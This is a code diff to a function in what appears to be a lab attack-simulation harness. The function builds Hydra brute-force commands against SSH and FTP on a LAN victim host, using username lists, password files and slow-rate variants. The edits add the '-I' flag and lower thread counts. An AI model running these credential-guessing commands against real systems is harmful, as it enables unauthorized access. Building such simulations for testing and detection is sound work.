@@ -429,7 +429,7 @@ def _brute_command(run: AttackRun) -> list[str]:
             service = "ssh" if run.variant_id == "hydra_ssh" else "ftp"
             lines = _hydra_password_file()
             lines.append(
-                f'hydra -l {SSH_USER} -P "$pw" -t 4 -f '
+                f'hydra -I -l {SSH_USER} -P "$pw" -t 2 -f '
                 f"{service}://{LAN_VICTIM}"
             )
             return ["sh", "-c", "\n".join(lines)]
@@ -438,14 +438,14 @@ def _brute_command(run: AttackRun) -> list[str]:
                 "uf=$(mktemp)",
                 "trap 'rm -f \"$uf\"' EXIT",
                 "printf '%s\\n' admin labadmin root operator test > \"$uf\"",
-                f"hydra -L \"$uf\" -p {SSH_WRONG_PASSWORD} -t 4 -f "
+                f"hydra -I -L \"$uf\" -p {SSH_WRONG_PASSWORD} -t 2 -f "
                 f"ssh://{LAN_VICTIM}",
             ]
             return ["sh", "-c", "\n".join(lines)]
         case "hydra_slow":
             lines = [
                 f"for i in $(seq 1 {attempts}); do",
-                f"  hydra -l {SSH_USER} -p \"lab-wrong-$i\" -t 1 -f "
+                f"  hydra -I -l {SSH_USER} -p \"lab-wrong-$i\" -t 1 -f "
                 f"ssh://{LAN_VICTIM}",
                 f"  sleep {_number(interval)}",
                 "done",
@@ -455,7 +455,7 @@ def _brute_command(run: AttackRun) -> list[str]:
             lines = [_require_env(SSH_PASSWORD_ENV)]
             for attempt in range(attempts):
                 lines.append(
-                    f'hydra -l {SSH_USER} -p "lab-wrong-{attempt}" -t 1 -f '
+                    f'hydra -I -l {SSH_USER} -p "lab-wrong-{attempt}" -t 1 -f '
                     f"ssh://{LAN_VICTIM} || true"
                 )
                 lines.append(f"sleep {_number(interval)}")
